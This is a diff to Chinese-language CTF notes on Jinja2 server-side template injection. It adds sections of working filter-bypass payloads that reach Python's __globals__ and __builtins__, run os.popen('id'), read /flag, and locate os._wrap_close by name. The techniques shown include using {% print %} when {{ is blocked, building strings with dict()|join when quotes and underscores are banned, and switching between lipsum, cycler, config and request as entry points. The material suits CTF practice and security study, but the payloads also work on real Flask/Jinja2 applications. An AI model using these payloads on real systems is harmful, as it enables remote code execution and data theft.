@@ -221,6 +221,90 @@ ${{7*7}}             # 可变语法
 {{ns.f}}
 ```
 
+### 3.5 `{{}}` 被禁时改用 `{%%}` + `print`
+
+`{{ }}` 是**表达式输出**，`{% %}` 是**语句**。禁了 `{{` 但没禁 `{%` 时，用 `print` 语句把结果打出来：
+
+```jinja
+{% print(lipsum.__globals__.os.popen('id').read()) %}
+```
+
+`{% set %}` 赋值后同样能输出：
+
+```jinja
+{% set x = lipsum.__globals__.os.popen('id').read() %}{% print(x) %}
+```
+
+**判据**：报错或过滤提示针对 `{{` / `}}`，但 `{%` / `%}` 仍可用。
+
+### 3.6 无字面量构造：`dict(...)|join`
+
+**引号和下划线全禁**时（`['"]`、`_` 都在黑名单），`dict(po=a,p=a)|join` 能在不写任何字符串字面量的前提下生成 `pop`：
+
+```jinja
+{# dict(po=a,p=a)|join → "pop"  #}
+{% set po = dict(po=a,p=a)|join %}
+{% set a  = (()|select|string|list)|attr(po)(24) %}   {# 取到一个下划线字符 '_' #}
+{% set ini = (a,a,dict(init=a)|join,a,a)|join() %}     {# → "__init__" #}
+{% set glo = (a,a,dict(globals=a)|join,a,a)|join() %}  {# → "__globals__" #}
+{% set geti= (a,a,dict(getitem=a)|join,a,a)|join() %}  {# → "__getitem__" #}
+{% set b   = (a,a,dict(builtins=a)|join,a,a)|join() %} {# → "__builtins__" #}
+{% set x   = (lipsum|attr(ini)|attr(glo)|attr(geti))(b) %}
+{% print(x.open('/flag').read()) %}
+```
+
+**为什么 `dict(po=a,p=a)|join` 能出 `pop`**：`join` 过滤器对 dict 迭代的是**键**，`po` 和 `p` 两个键去重后是 `{po, p}`，join 结果 `"po"+"p"` = `"pop"`。
+
+**为什么 `(()|select|string|list)|attr('pop')(24)` 是下划线**：空元组的 `select` 迭代器转成字符串是 `<generator object select_or_reject at 0x...>`，`list` 化后取下标能捞到 `_`（`__` 在 `select_or_reject` 里）。下标随 Python 版本变，**24 只是常见值，先试 24 / 25 / 26**。
+
+**判据**：过滤器同时禁 `'` `"` `_`，但允许 `|`（过滤器）和 `dict`/`select`/`string`/`list` 这些名字 —— 这就是「无字面量构造」的完整前提。
+
+### 3.7 关键字被拦时的等价名
+
+`__globals__` 被拦不代表路断了，同一个模块字典还有别的入口：
+
+```jinja
+{{lipsum.__globals__}}                     {# 被拦 #}
+{{lipsum|attr('__glo'+'bals__')}}          {# 拼接 #}
+{{lipsum.__init__.__globals__}}            {# 换前缀，绕「__globals__ 前必须是函数」类正则 #}
+{{cycler.__init__.__globals__}}
+{{namespace.__init__.__globals__}}
+{{joiner.__init__.__globals__}}
+```
+
+**判据**：`lipsum` / `cycler` / `joiner` / `namespace` 是 Jinja2 注入的**全局函数**，四个都有 `__globals__`。拦了一个就换另一个。
+
+**`__subclasses__` 被清空时**：`().__class__.__bases__[0].__subclasses__()` 返回空表，说明沙箱删了 `__subclasses__` 的结果或过滤了它。此时走 `globals` 路线（上面四个函数），不要死磕 `subclasses`。
+
+### 3.8 任意标识符都能当 `__init__` 入口
+
+**最省事的判据**：模板里任何**已存在的变量名**都能接 `.__init__.__globals__`，因为它最终落到 `object.__init__`：
+
+```jinja
+{{x.__init__.__globals__['__builtins__']['eval']("__import__('os').popen('id').read()")}}
+{{config.__init__.__globals__['__builtins__'].open('/flag').read()}}
+{{url_for.__globals__['__builtins__']['eval']("...")}}
+{{request.__init__.__globals__}}
+```
+
+`x` 可以是 `config`、`request`、`url_for`、`lipsum`、`self`、甚至 `flag`（若上下文里有）—— **名字本身不重要，只要它是个对象**。
+
+**为什么能行**：`obj.__init__` 拿的是**类的构造函数**（`object.__init__`），而 `object.__init__.__globals__` 就是 `builtins` 所在的模块字典。
+
+**判据**：`__class__` / `__mro__` / `__subclasses__` 被禁，但还能写 `.__init__.__globals__` —— 这条路**不经过 `__class__`**，很多过滤器只拦前者。
+
+**按名字找 `os._wrap_close` 而不是记索引**（索引随 Python 版本变，名字不变）：
+
+```jinja
+{% for c in ''.__class__.__base__.__subclasses__() %}
+  {% if c.__name__ == '_wrap_close' %}
+    {% print(c.__init__.__globals__['popen']('id').read()) %}
+  {% endif %}
+{% endfor %}
+```
+
+**判据**：写死索引（`[258]`、`[138]`）的 payload 换环境就废。**按 `__name__` 匹配是唯一可移植的写法**，代价是 payload 变长、可能需要 `{%for%}`。
+
 ---
 
 ## 四、其他 Python 模板引擎
@@ -387,7 +471,7 @@ p= x
 
 ## 相关资源
 
-- **靶场WP**: [[web/赛事专题/靶场复盘/web361.md|ctfshow-SSTI WP]] | [[web/赛事专题/靶场复盘/前言.md|ssti入门知识点]]
+- **引擎识别与绕过**: [[web/漏洞分类/注入类/服务端注入总入口.md|服务端注入总入口 §3]] | [[web/漏洞分类/注入类/服务端高级技巧.md|服务端高级技巧 §4]]
 - **关联**: [[web/实战打法/什么是rce.md|命令执行.md]] — SSTI最终效果是RCE | [[web/实战打法/JWT（JSON Web Token）安全.md|JWT.md]] — JWT中的SSTI利用
 - **代码审计**: 模板注入通常通过Flask/Jinja2审计发现 | [[web/实战打法/PHP 代码审计.md|php代码审计.md]] — Twig模板审计
 - **Payload速查**: [[web/载荷与字典/Payload 速查表.md|PAYLOAD-CHEATSHEET.md]] 第四节
